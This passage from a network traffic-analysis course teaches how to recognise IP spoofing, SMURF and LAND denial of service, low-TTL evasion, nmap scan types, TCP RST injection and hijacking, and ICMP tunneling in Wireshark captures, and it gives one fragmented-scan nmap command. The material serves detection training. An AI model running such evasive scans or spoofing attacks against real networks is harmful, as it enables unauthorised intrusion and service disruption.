+<p>Secondarily, an attacker might define a maximum transmission unit size like this in order to fragment their port scanning packets.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nmap -f 10 &lt;host ip&gt;
+</code></pre></div><p>In doing so they will generate IP packets with a maximum size of 10. Seeing a ton of fragmentation from a host can be an indicator of this attack, and it would look like the following.</p>
+<p><img class="md-image" src="../../assets/media/20/20c5ef3854720ef1.webp" alt="Wireshark capture showing ICMP echo request from 192.168.10.5 to 0.0.0.10 with no response. Includes fragmented IPv4 and TCP packets with SYN and ACK flags." width="1139" height="190" loading="lazy" decoding="async" data-full="../../assets/media/20/20c5ef3854720ef1.webp" data-caption="Wireshark capture showing ICMP echo request from 192.168.10.5 to 0.0.0.10 with no response. Includes fragmented IPv4 and TCP packets with SYN and ACK flags."></p>
+<p>However, the more notable indicator of a fragmentation scan, regardless of its evasion use is the single host to many ports issues that it generates. Let's take the following for instance.</p>
+<p><img class="md-image" src="../../assets/media/30/30998ffecc01b385.webp" alt="Wireshark capture showing TCP packets between 192.168.10.5 and 192.168.10.1. Includes SYN, RST, and ACK flags, with fragmented IPv4 packets." width="1143" height="360" loading="lazy" decoding="async" data-full="../../assets/media/30/30998ffecc01b385.webp" data-caption="Wireshark capture showing TCP packets between 192.168.10.5 and 192.168.10.1. Includes SYN, RST, and ACK flags, with fragmented IPv4 packets."></p>
+<p>In this case, the destination host would respond with RST flags for ports which do not have an active service running on them (aka closed ports). This pattern is a clear indication of a fragmented scan.</p>
+<p>If our Wireshark is not reassembling packets for our inspection, we can make a quick change in our preferences for the IPv4 protocol.</p>
+<p><img class="md-image" src="../../assets/media/d6/d6db5cde663b10a3.webp" alt="Wireshark preferences window for IPv4 settings. Options include decoding TOS field, reassembling fragmented datagrams, showing IPv4 summary, validating checksum, supporting packet capture, enabling geolocation, interpreting security flag, and heuristic sub-dissectors." width="693" height="507" loading="lazy" decoding="async" data-full="../../assets/media/d6/d6db5cde663b10a3.webp" data-caption="Wireshark preferences window for IPv4 settings. Options include decoding TOS field, reassembling fragmented datagrams, showing IPv4 summary, validating checksum, supporting packet capture, enabling geolocation, interpreting security flag, and heuristic sub-dissectors."></p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>IP Source &amp; Destination Spoofing Attacks<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are many cases where we might see irregular traffic for IPv4 and IPv6 packets. In many such cases, this might be done through the source and destination IP fields. We should always consider the following when analyzing these fields for our traffic analysis efforts.</p>
+<ol>
+<li>
+<p><code>The Source IP Address should always be from our subnet</code> - If we notice that an incoming packet has an IP source from outside of our local area network, this can be an indicator of packet crafting.</p>
+</li>
+<li>
+<p><code>The Source IP for outgoing traffic should always be from our subnet</code> - If the source IP is from a different IP range than our own local area network, this can be an indicator of malicious traffic that is originating from inside our network.</p>
+</li>
+</ol>
+<p>An attacker might conduct these packet crafting attacks towards the source and destination IP addresses for many different reasons or desired outcomes. Here are a few that we can look for:</p>
+<ol>
+<li>
+<p><code>Decoy Scanning</code> - In an attempt to bypass firewall restrictions, an attacker might change the source IP of packets to enumerate further information about a host in another network segment. Through changing the source to something within the same subnet as the target host, the attacker might succeed in firewall evasion.</p>
+</li>
+<li>
+<p><code>Random Source Attack DDoS</code> - Through random source crafting an attacker might be able to send tons of traffic to the same port on the victim host. This in many cases, is used to exhaust resources of our network controls or on the destination host.</p>
+</li>
+<li>
+<p><code>LAND Attacks</code> - LAND Attacks operate similarly to Random Source denial-of-service attacks in the nature that the source address is set to the same as the destination hosts. In doing so the attacker might be able to exhaust network resources or cause crashes on the target host.</p>
+</li>
+<li>
+<p><code>SMURF Attacks</code> - Similar to LAND and Random Source attacks, SMURF attacks work through the attacker sending large amounts of ICMP packets to many different hosts. However, in this case the source address is set to the victim machines, and all of the hosts which receive this ICMP packet respond with an ICMP reply causing resource exhaustion on the crafted source address (victim).</p>
+</li>
+<li>
+<p><code>Initialization Vector Generation</code> - In older wireless networks such as wired equivalent privacy, an attacker might capture, decrypt, craft, and re-inject a packet with a modified source and destination IP address in order to generate initialization vectors to build a decryption table for a statistical attack. These can be seen in nature by noticing an excessive amount of repeated packets between hosts.</p>
+</li>
+</ol>
+<p>It is important to note, that unlike ARP poisoning, the attacks we will be exploring in this section derive from IP layer communications and not ARP poisoning necessarily. However, these attacks tend to be conducted in tandem for most nefarious activities.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Finding Decoy Scanning Attempts</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>decoy_scanning_nmap.pcapng</code></li>
+</ul>
+<p>Simply put, when an attacker wants to gather information, they might change their source address to be the same as another legitimate host, or in some cases entirely different from any real host. This is to attempt to evade IDS/Firewall controls, and it can be easily observed.</p>
+<p>In the case of decoy scanning, we will notice some strange behavior.</p>
+<ol>
+<li><code>Initial Fragmentation from a fake address</code></li>
+<li><code>Some TCP traffic from the legitimate source address</code></li>
+</ol>
+<p><img class="md-image" src="../../assets/media/29/298ad2984f6ffcfc.webp" alt="Wireshark capture showing network traffic between IP 192.168.10.5 and 0.0.0.10, including ICMP echo requests, TCP SYN and ACK packets, and fragmented IPv4 protocols." width="1144" height="445" loading="lazy" decoding="async" data-full="../../assets/media/29/298ad2984f6ffcfc.webp" data-caption="Wireshark capture showing network traffic between IP 192.168.10.5 and 0.0.0.10, including ICMP echo requests, TCP SYN and ACK packets, and fragmented IPv4 protocols."></p>
+<p>Secondarily, in this attack the attacker might be attempting to cloak their address with a decoy, but the responses for multiple closed ports will still be directed towards them with the RST flags denoted for TCP.</p>
+<p><img class="md-image" src="../../assets/media/3c/3c814d53d8e3add1.webp" alt="Wireshark capture showing network traffic between IP 192.168.10.4 and 192.168.10.1, including TCP RST, ACK, and SYN packets, and fragmented IPv4 protocols." width="1137" height="172" loading="lazy" decoding="async" data-full="../../assets/media/3c/3c814d53d8e3add1.webp" data-caption="Wireshark capture showing network traffic between IP 192.168.10.4 and 192.168.10.1, including TCP RST, ACK, and SYN packets, and fragmented IPv4 protocols."></p>
+<p>We will definitely notice this in the case of a large port block which has no services running on the victim host.</p>
+<p><img class="md-image" src="../../assets/media/43/43c44aee62742f41.webp" alt="Wireshark capture showing TCP traffic between IP 192.168.10.1 and 192.168.10.5, including RST, ACK, and SYN packets." width="1142" height="374" loading="lazy" decoding="async" data-full="../../assets/media/43/43c44aee62742f41.webp" data-caption="Wireshark capture showing TCP traffic between IP 192.168.10.1 and 192.168.10.5, including RST, ACK, and SYN packets."></p>
+<p>As such, another simple way that we can prevent this attack beyond just detecting it through our traffic analysis efforts is the following.</p>
+<ol>
+<li>
+<p><code>Have our IDS/IPS/Firewall act as the destination host would</code> - In the sense that reconstructing the packets gives a clear indication of malicious activity.</p>
+</li>
+<li>
+<p><code>Watch for connections started by one host, and taken over by another</code> - The attacker after all has to reveal their true source address in order to see that a port is open. This is strange behavior and we can define our rules to prevent it.</p>
+</li>
+</ol>
+<h2 id="section-7-h2-2" class="anchored">Finding Random Source Attacks</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>ICMP_rand_source.pcapng</code></li>
+<li><code>ICMP_rand_source_larg_data.pcapng</code></li>
+<li><code>TCP_rand_source_attacks.pcapng</code></li>
+</ul>
+<p>On the opposite side of things, we can begin to explore denial-of-service attacks through source and destination address spoofing. One of the primary and notable examples is random source attacks. These can be conducted in many different flavors. However, notably this can be done like the opposite of a SMURF attack, in which many hosts will ping one host which does not exist, and the pinged host will ping back all others and get no reply.</p>
+<p><img class="md-image" src="../../assets/media/02/0259ba1388adb42f.webp" alt="Wireshark capture showing ICMP echo replies from IP 192.168.10.5 to various destinations." width="990" height="239" loading="lazy" decoding="async" data-full="../../assets/media/02/0259ba1388adb42f.webp" data-caption="Wireshark capture showing ICMP echo replies from IP 192.168.10.5 to various destinations."></p>
+<p>We should also consider that attackers might fragment these random hosts communications in order to draw out more resource exhaustion.</p>
+<p><img class="md-image" src="../../assets/media/b5/b52c5675d02b11c8.webp" alt="Wireshark capture showing fragmented IPv4 and ICMP echo reply traffic between IP 192.168.10.5 and 111.43.91.100" width="1179" height="361" loading="lazy" decoding="async" data-full="../../assets/media/b5/b52c5675d02b11c8.webp" data-caption="Wireshark capture showing fragmented IPv4 and ICMP echo reply traffic between IP 192.168.10.5 and 111.43.91.100"></p>
+<p>However in many cases, like LAND attacks, these attacks will be used by attackers to exhaust resources to one specific service on a port. Instead of spoofing the source address to be the same as the destination, the attacker might randomize them. We might notice the following.</p>
+<p><img class="md-image" src="../../assets/media/16/16d1218a080d36b6.webp" alt="Wireshark capture showing TCP SYN packets from various sources to IP 192.168.10.1 on port 80." width="872" height="310" loading="lazy" decoding="async" data-full="../../assets/media/16/16d1218a080d36b6.webp" data-caption="Wireshark capture showing TCP SYN packets from various sources to IP 192.168.10.1 on port 80."></p>
+<p>In this case, we have a few indicators of nefarious behavior:</p>
+<ol>
+<li><code>Single Port Utilization from random hosts</code></li>
+<li><code>Incremental Base Port with a lack of randomization</code></li>
+<li><code>Identical Length Fields</code></li>
+</ol>
+<p>In many real world cases, like a web server, we may have many different users utilizing the same port. However, these requests are contrary of our indicators. Such that they will have different lengths and the base ports will not exhibit this behavior.</p>
+<h2 id="section-7-h2-3" class="anchored">Finding Smurf Attacks</h2>
+<p>SMURF Attacks are a notable distributed denial-of-service attack, in the nature that they operate through causing random hosts to ping the victim host back. Simply put, an attacker conducts these like the following:</p>
+<ol>
+<li>
+<p><code>The attacker will send an ICMP request to live hosts with a spoofed address of the victim host</code></p>
+</li>
+<li>
+<p><code>The live hosts will respond to the legitimate victim host with an ICMP reply</code></p>
+</li>
+<li>
+<p><code>This may cause resource exhaustion on the victim host</code></p>
+</li>
+</ol>
+<p>One of the things we can look for in our traffic behavior is an excessive amount of ICMP replies from a single host to our affected host. Sometimes attackers will include fragmentation and data on these ICMP requests to make the traffic volume larger.</p>
+<p><img class="md-image" src="../../assets/media/08/08c15e176ae62f58.webp" alt="Wireshark capture showing fragmented IPv4 and ICMP echo request traffic between IP 192.168.10.5 and 192.168.10.1" width="1171" height="360" loading="lazy" decoding="async" data-full="../../assets/media/08/08c15e176ae62f58.webp" data-caption="Wireshark capture showing fragmented IPv4 and ICMP echo request traffic between IP 192.168.10.5 and 192.168.10.1"></p>
+<p>We might notice many different hosts pinging our single host, and in this case it represents the basic nature of SMURF attacks.</p>
+<p><img class="md-image" src="../../assets/media/3c/3c14e85ed41a5560.webp" alt="Wireshark capture showing ICMP echo requests and replies between IP 10.174.15.16 and 10.174.15.19, with some requests having no response" width="1107" height="462" loading="lazy" decoding="async" data-full="../../assets/media/3c/3c14e85ed41a5560.webp" data-caption="Wireshark capture showing ICMP echo requests and replies between IP 10.174.15.16 and 10.174.15.19, with some requests having no response"></p>
+<p><strong>Image From</strong>: <a href="https://techofide.com/blogs/what-is-smurf-attack-what-is-the-denial-of-service-attack-practical-ddos-attack-step-by-step-guide/" target="_blank" rel="noopener noreferrer">https://techofide.com/blogs/what-is-smurf-attack-what-is-the-denial-of-service-attack-practical-ddos-attack-step-by-step-guide/</a></p>
+<h2 id="section-7-h2-4" class="anchored">Finding LAND Attacks</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>LAND-DoS.pcapng</code></li>
+</ul>
+<p>LAND attacks operate through an attacker spoofing the source IP address to be the same as the destination. These denial-of-service attacks work through sheer volume of traffic and port re-use. Essentially, if all base ports are occupied, it makes real connections much more difficult to establish to our affected host.</p>
+<p><img class="md-image" src="../../assets/media/ac/aca3be899e4f78c2.webp" alt="Wireshark capture showing TCP SYN packets from IP 192.168.10.1 to 192.168.10.1 on port 80." width="875" height="328" loading="lazy" decoding="async" data-full="../../assets/media/ac/aca3be899e4f78c2.webp" data-caption="Wireshark capture showing TCP SYN packets from IP 192.168.10.1 to 192.168.10.1 on port 80."></p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>IP Time-to-Live Attacks<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>ip_ttl.pcapng</code></li>
+</ul>
+<hr>
+<p>Time-to-Live attacks are primarily utilized as a means of evasion by attackers. Basically speaking the attacker will intentionally set a very low TTL on their IP packets in order to attempt to evade firewalls, IDS, and IPS systems. These work like the following.</p>
+<p><img class="md-image" src="../../assets/media/46/46c2b3324d5d10f3.webp" alt="Network diagram showing an attacker originating from a computer, passing through two routers with decreasing TTL values, reaching a destination computer with TTL 0." width="700" height="365" loading="lazy" decoding="async" data-full="../../assets/media/46/46c2b3324d5d10f3.webp" data-caption="Network diagram showing an attacker originating from a computer, passing through two routers with decreasing TTL values, reaching a destination computer with TTL 0."></p>
+<ol>
+<li>
+<p>The attacker will craft an IP packet with an intentionally low TTL value (1, 2, 3 and so on).</p>
+</li>
+<li>
+<p>Through each host that this packet passes through this TTL value will be decremented by one until it reaches zero.</p>
+</li>
+<li>
+<p>Upon reaching zero this packet will be discarded. The attacker will try to get this packet discarded before it reaches a firewall or filtering system to avoid detection/controls.</p>
+</li>
+<li>
+<p>When the packets expire, the routers along the path generate ICMP Time Exceeded messages and send them back to the source IP address.</p>
+</li>
+</ol>
+<h4>Finding Irregularities in IP TTL</h4>
+<p>For starters, we can begin to dump our traffic and open it in Wireshark. Detecting this in small amounts can be difficult, but fortunately for us attackers will most times utilize ttl manipulation in port scanning efforts. Right away we might notice something like the following.</p>
+<p><img class="md-image" src="../../assets/media/ec/ec8dfac88c51db69.webp" alt="Wireshark capture showing TCP SYN packets from IP 192.168.10.5 to 192.168.10.1 on port 80" width="872" height="258" loading="lazy" decoding="async" data-full="../../assets/media/ec/ec8dfac88c51db69.webp" data-caption="Wireshark capture showing TCP SYN packets from IP 192.168.10.5 to 192.168.10.1 on port 80"></p>
+<p>However, we might also notice a returned SYN, ACK message from one of our legitimate service ports on our affected host. In doing so, the attacker might have successfully evaded one of our firewall controls.</p>
+<p><img class="md-image" src="../../assets/media/b8/b8aa642faaab477b.webp" alt="Wireshark capture showing TCP SYN packets from IP 192.168.10.5 to 192.168.10.1 on port 80, followed by a SYN-ACK response." width="1027" height="460" loading="lazy" decoding="async" data-full="../../assets/media/b8/b8aa642faaab477b.webp" data-caption="Wireshark capture showing TCP SYN packets from IP 192.168.10.5 to 192.168.10.1 on port 80, followed by a SYN-ACK response."></p>
+<p>So, if we were to open one of these packets, we could realistically see why this is. Suppose we opened the IPv4 tab in Wireshark for any of these packets. We might notice a very low TTL like the following.</p>
+<p><img class="md-image" src="../../assets/media/25/25dc1c3acd56e7c6.webp" alt="Packet details showing IPv4 from 192.168.10.5 to 192.168.10.1, protocol TCP, TTL 3." width="500" height="255" loading="lazy" decoding="async" data-full="../../assets/media/25/25dc1c3acd56e7c6.webp" data-caption="Packet details showing IPv4 from 192.168.10.5 to 192.168.10.1, protocol TCP, TTL 3."></p>
+<p>As such, we can implement a control which discards or filters packets that do not have a high enough TTL. In doing so, we can prevent these forms of IP packet crafting attacks.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>TCP Handshake Abnormalities<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Innately, when attackers are gaining information on our TCP services, we might notice a few odd behaviors during our traffic analysis efforts. Firstly, let's consider how normal TCP connections work with their 3-way handshake.</p>
+<p><img class="md-image" src="../../assets/media/90/907c316d9063ff50.webp" alt="Diagram showing TCP three-way handshake: Client sends SYN to Server, Server replies with SYN/ACK, Client sends ACK." width="368" height="178" loading="lazy" decoding="async" data-full="../../assets/media/90/907c316d9063ff50.webp" data-caption="Diagram showing TCP three-way handshake: Client sends SYN to Server, Server replies with SYN/ACK, Client sends ACK."></p>
+<p>To initiate a TCP connection for whatever purpose the client first sends the machine it is attempting to connect to a TCP SYN request to begin the TCP connection.</p>
+<p>If this port is open, and in fact able to be connected to, the machine responds with a TCP SYN/ACK to acknowledge that the connection is valid and able to be used. However, we should consider all TCP flags.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Flags</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>URG (Urgent)</code></td>
+<td>This flag is to denote urgency with the current data in stream.</td>
+</tr>
+<tr>
+<td><code>ACK (Acknowledgement)</code></td>
+<td>This flag acknowledges receipt of data.</td>
+</tr>
+<tr>
+<td><code>PSH (Push)</code></td>
+<td>This flag instructs the TCP stack to immediately deliver the received data to the application layer, and bypass buffering.</td>
+</tr>
+<tr>
+<td><code>RST (Reset)</code></td>
+<td>This flag is used for termination of the TCP connection (we will dive into hijacking and RST attacks soon).</td>
+</tr>
+<tr>
+<td><code>SYN (Synchronize)</code></td>
+<td>This flag is used to establish an initial connection with TCP.</td>
+</tr>
+<tr>
+<td><code>FIN (Finish)</code></td>
+<td>This flag is used to denote the finish of a TCP connection. It is used when no more data needs to be sent.</td>
+</tr>
+<tr>
+<td><code>ECN (Explicit Congestion Notification)</code></td>
+<td>This flag is used to denote congestion within our network, it is to let the hosts know to avoid unnecessary re-transmissions.</td>
+</tr>
+</tbody>
+</table></div><p>As such, when we are performing our traffic analysis efforts we can look for the following strange conditions:</p>
+<ol>
+<li>
+<p><code>Too many flags of a kind or kinds</code> - This could show us that scanning is occurring within our network.</p>
+</li>
+<li>
+<p><code>The usage of different and unusual flags</code> - Sometimes this could indicate a TCP RST attack, hijacking, or simply some form of control evasion for scanning.</p>
+</li>
+<li>
+<p><code>Solo host to multiple ports, or solo host to multiple hosts</code> - Easy enough, we can find scanning as we have done before by noticing where these connections are going from one host. In a lot of cases, we may even need to consider decoy scans and random source attacks.</p>
+</li>
+</ol>
+<h2 id="section-9-h2-1" class="anchored">Excessive SYN Flags</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_syn_scan.pcapng</code></li>
+</ul>
+<p>Right away one of the traffic patterns that we can notice is too many SYN flags. This is a prime example of nmap scanning. Simply put, the adversary will send TCP SYN packets to the target ports. In the case where our port is open, our machine will respond with a SYN-ACK packet to continue the handshake, which will then be met by an RST from the attackers scanner. However, we can get lost in the RSTs here as our machine will respond with RST for closed ports.</p>
+<p><img class="md-image" src="../../assets/media/c8/c8046d78838371bd.webp" alt="Wireshark capture showing TCP SYN and RST, ACK packets between IP 192.168.10.5 and 192.168.10.1 on port 80." width="976" height="362" loading="lazy" decoding="async" data-full="../../assets/media/c8/c8046d78838371bd.webp" data-caption="Wireshark capture showing TCP SYN and RST, ACK packets between IP 192.168.10.5 and 192.168.10.1 on port 80."></p>
+<p>However it is worth noting that there are two primary scan types we might detect that use the SYN flag. These are:</p>
+<ol>
+<li>
+<p><code>SYN Scans</code> - In these scans the behavior will be as we see, however the attacker will pre-emptively end the handshake with the RST flag.</p>
+</li>
+<li>
+<p><code>SYN Stealth Scans</code> - In this case the attacker will attempt to evade detection by only partially completing the TCP handshake.</p>
+</li>
+</ol>
+<h2 id="section-9-h2-2" class="anchored">No Flags</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_null_scan.pcapng</code></li>
+</ul>
+<p>On the opposite side of things, the attacker might send no flags. This is what is commonly referrred to as a NULL scan. In a NULL scan an attacker sends TCP packets with no flags. TCP connections behave like the following when a NULL packet is received.</p>
+<ol>
+<li>
+<p><code>If the port is open</code> - The system will not respond at all since there is no flags.</p>
+</li>
+<li>
+<p><code>If the port is closed</code> - The system will respond with an RST packet.</p>
+</li>
+</ol>
+<p>As such a NULL scan might look like the following.</p>
+<p><img class="md-image" src="../../assets/media/51/51d7b27bb15e6bee.webp" alt="Wireshark capture showing TCP packets from IP 192.168.10.5 to 192.168.10.1, with various sequence numbers and ports." width="935" height="410" loading="lazy" decoding="async" data-full="../../assets/media/51/51d7b27bb15e6bee.webp" data-caption="Wireshark capture showing TCP packets from IP 192.168.10.5 to 192.168.10.1, with various sequence numbers and ports."></p>
+<h2 id="section-9-h2-3" class="anchored">Too Many ACKs</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_ack_scan.pcapng</code></li>
+</ul>
+<p>On the other hand, we might notice an excessive amount of acknowledgements between two hosts. In this case the attacker might be employing the usage of an ACK scan. In the case of an ACK scan TCP connections will behave like the following.</p>
+<ol>
+<li>
+<p><code>If the port is open</code> - The affected machine will either not respond, or will respond with an RST packet.</p>
+</li>
+<li>
+<p><code>If the port is closed</code> - The affected machine will respond with an RST packet.</p>
+</li>
+</ol>
+<p>So, we might see the following traffic which would indicate an ACK scan.</p>
+<p><img class="md-image" src="../../assets/media/23/23a9ccb0a34c96a8.webp" alt="Wireshark capture showing TCP ACK and RST packets between IP 192.168.10.5 and 192.168.10.1" width="948" height="375" loading="lazy" decoding="async" data-full="../../assets/media/23/23a9ccb0a34c96a8.webp" data-caption="Wireshark capture showing TCP ACK and RST packets between IP 192.168.10.5 and 192.168.10.1"></p>
+<h2 id="section-9-h2-4" class="anchored">Excessive FINs</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_fin_scan.pcapng</code></li>
+</ul>
+<p>Using another part of the handshake, an attacker might utilize a FIN scan. In this case, all TCP packets will be marked with the FIN flag. We might notice the following behavior from our affected machine.</p>
+<ol>
+<li>
+<p><code>If the port is open</code> - Our affected machine simply will not respond.</p>
+</li>
+<li>
+<p><code>If the port is closed</code> - Our affected machine will respond with an RST packet.</p>
+</li>
+</ol>
+<p><img class="md-image" src="../../assets/media/c2/c2745bf8d254db04.webp" alt="Wireshark capture showing TCP FIN, RST, and ACK packets between IP 192.168.10.5 and 192.168.10.1" width="960" height="393" loading="lazy" decoding="async" data-full="../../assets/media/c2/c2745bf8d254db04.webp" data-caption="Wireshark capture showing TCP FIN, RST, and ACK packets between IP 192.168.10.5 and 192.168.10.1"></p>
+<h2 id="section-9-h2-5" class="anchored">Just too many flags</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>nmap_xmas_scan.pcapng</code></li>
+</ul>
+<p>Let's say the attacker just wanted to throw spaghetti at the wall. In that case, they might utilize a Xmas tree scan, which is when they put all TCP flags on their transmissions. Similarly, our affected host might respond like the following when all flags are set.</p>
+<ol>
+<li>
+<p><code>If the port is open</code> - The affected machine will not respond, or at least it will with an RST packet.</p>
+</li>
+<li>
+<p><code>If the port is closed</code> - The affected machine will respond with an RST packet.</p>
+</li>
+</ol>
+<p>Xmas tree scans are pretty easy to spot and look like the following.</p>
+<p><img class="md-image" src="../../assets/media/fa/fab76a7e8a772aec.webp" alt="Wireshark capture showing TCP FIN, PSH, URG, RST, and ACK packets between IP 192.168.10.5 and 192.168.10.1" width="1019" height="376" loading="lazy" decoding="async" data-full="../../assets/media/fa/fab76a7e8a772aec.webp" data-caption="Wireshark capture showing TCP FIN, PSH, URG, RST, and ACK packets between IP 192.168.10.5 and 192.168.10.1"></p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>TCP Connection Resets &amp; Hijacking<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Unfortunately, TCP does not provide the level of protection to prevent our hosts from having their connections terminated or hijacked by an attacker. As such, we might notice that a connection gets terminated by an RST packet, or hijacked through connection hijacking.</p>
+<h2 id="section-10-h2-1" class="anchored">TCP Connection Termination</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>RST_Attack.pcapng</code></li>
+</ul>
+<p>Suppose an adversary wanted to cause denial-of-service conditions within our network. They might employ a simple TCP RST Packet injection attack, or TCP connection termination in simple terms.</p>
+<p>This attack is a combination of a few conditions:</p>
+<ol>
+<li>
+<p><code>The attacker will spoof the source address to be the affected machine's</code></p>
+</li>
+<li>
+<p><code>The attacker will modify the TCP packet to contain the RST flag to terminate the connection</code></p>
+</li>
+<li>
+<p><code>The attacker will specify the destination port to be the same as one currently in use by one of our machines.</code></p>
+</li>
+</ol>
+<p>As such, we might notice an excessive amount of packets going to one port.</p>
+<p><img class="md-image" src="../../assets/media/07/07e47cbf15b9c9b3.webp" alt="Wireshark capture showing TCP RST packets from IP 192.168.10.4 to 192.168.10.1 on port 80" width="875" height="344" loading="lazy" decoding="async" data-full="../../assets/media/07/07e47cbf15b9c9b3.webp" data-caption="Wireshark capture showing TCP RST packets from IP 192.168.10.4 to 192.168.10.1 on port 80"></p>
+<p>One way we can verify that this is indeed a TCP RST attack is through the physical address of the transmitter of these TCP RST packets. Suppose, the IP address 192.168.10.4 is registered to aa:aa:aa:aa:aa:aa in our network device list, and we notice an entirely different MAC sending these like the following.</p>
+<p><img class="md-image" src="../../assets/media/eb/eb52a405d7ad5416.webp" alt="Packet details showing Ethernet, IPv4, and TCP headers from 192.168.10.4 to 192.168.10.1, source port 2615, destination port 80" width="1031" height="89" loading="lazy" decoding="async" data-full="../../assets/media/eb/eb52a405d7ad5416.webp" data-caption="Packet details showing Ethernet, IPv4, and TCP headers from 192.168.10.4 to 192.168.10.1, source port 2615, destination port 80"></p>
+<p>This would indicate malicious activity within our network, and we could conclude that this is likely a TCP RST Attack. However, it is worth noting that an attacker might spoof their MAC address in order to further evade detection. In this case, we could notice retransmissions and other issues as we saw in the ARP poisoning section.</p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">TCP Connection Hijacking</h2>
+<p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>TCP-hijacking.pcap</code></li>
+</ul>
+<p>For more advanced actors, they might employ TCP connection hijacking. In this case the attacker will actively monitor the target connection they want to hijack.</p>
+<p>The attacker will then conduct sequence number prediction in order to inject their malicious packets in the correct order. During this injection they will spoof the source address to be the same as our affected machine.</p>
+<p>The attacker will need to block ACKs from reaching the affected machine in order to continue the hijacking. They do this either through delaying or blocking the ACK packets. As such, this attack is very commonly employed with ARP poisoning, and we might notice the following in our traffic analysis.</p>
+<p><img class="md-image" src="../../assets/media/cf/cfda1fcf78ec35ee.webp" alt="TCP retransmission packets from port 23 to 36212 with PSH, ACK flags." width="300" height="50" loading="lazy" decoding="async" data-full="../../assets/media/cf/cfda1fcf78ec35ee.webp" data-caption="TCP retransmission packets from port 23 to 36212 with PSH, ACK flags."></p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>ICMP Tunneling<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>icmp_tunneling.pcapng</code></li>
+</ul>
+<hr>
+<p>Tunneling is a technique employed by adversaries in order to exfiltrate data from one location to another. There are many different kinds of tunneling, and each different kind uses a different protocol. Commonly, attackers may utilize proxies to bypass our network controls, or protocols that our systems and controls allow.</p>
+<h2 id="section-11-h2-1" class="anchored">Basics of Tunneling</h2>
+<p>Essentially, when an attacker wants to communicate data to another host, they may employ tunneling. In many cases, we might notice this through the attacker possessing some command and control over one of our machines. As noted, tunneling can be conducted in many different ways. One of the more common types is SSH tunneling. However, proxy-based, HTTP, HTTPs, DNS, and other types can be observed in similar ways.</p>
+<p><img class="md-image" src="../../assets/media/12/123190f0aaf8c130.webp" alt="Diagram showing SSH tunnel from localhost:9999 to instance web server on port 80 using SSH command." width="900" height="375" loading="lazy" decoding="async" data-full="../../assets/media/12/123190f0aaf8c130.webp" data-caption="Diagram showing SSH tunnel from localhost:9999 to instance web server on port 80 using SSH command."></p>
+<p>The idea behind tunneling is that an attacker will be able to expand their command and control and bypass our network controls through the protocol of their choosing.</p>
+<h2 id="section-11-h2-2" class="anchored">ICMP Tunneling</h2>
+<p>In the case of ICMP tunneling an attacker will append data they want to exfiltrate to the outside world or another host in the data field in an ICMP request. This is done with the intention to hide this data among a common protocol type like ICMP, and hopefully get lost within our network traffic.</p>
+<p><img class="md-image" src="../../assets/media/02/029eba69eb49297a.webp" alt="Diagram showing Host A sending an Echo Request to Server, and Server sending an Echo Reply back." width="876" height="403" loading="lazy" decoding="async" data-full="../../assets/media/02/029eba69eb49297a.webp" data-caption="Diagram showing Host A sending an Echo Request to Server, and Server sending an Echo Reply back."></p>
+<h2 id="section-11-h2-3" class="anchored">Finding ICMP Tunneling</h2>
+<p>Since ICMP tunneling is primarily done through an attacker adding data into the data field for ICMP, we can find it by looking at the contents of data per request and reply.</p>
+<p><img class="md-image" src="../../assets/media/45/4546a14a74fac5e6.webp" alt="Wireshark capture showing ICMP echo requests and replies between IP 192.168.10.5 and 192.168.10.1, followed by fragmented IPv4 packets." width="1167" height="359" loading="lazy" decoding="async" data-full="../../assets/media/45/4546a14a74fac5e6.webp" data-caption="Wireshark capture showing ICMP echo requests and replies between IP 192.168.10.5 and 192.168.10.1, followed by fragmented IPv4 packets."></p>
+<p>We can filter our wireshark capture to only ICMP requests and replies by entering ICMP into the filter bar.</p>
+<p><img class="md-image" src="../../assets/media/d2/d228c312f3d34579.webp" alt="Wireshark capture showing ICMP echo requests and replies between IP 192.168.10.5 and 192.168.10.1" width="1088" height="276" loading="lazy" decoding="async" data-full="../../assets/media/d2/d228c312f3d34579.webp" data-caption="Wireshark capture showing ICMP echo requests and replies between IP 192.168.10.5 and 192.168.10.1"></p>
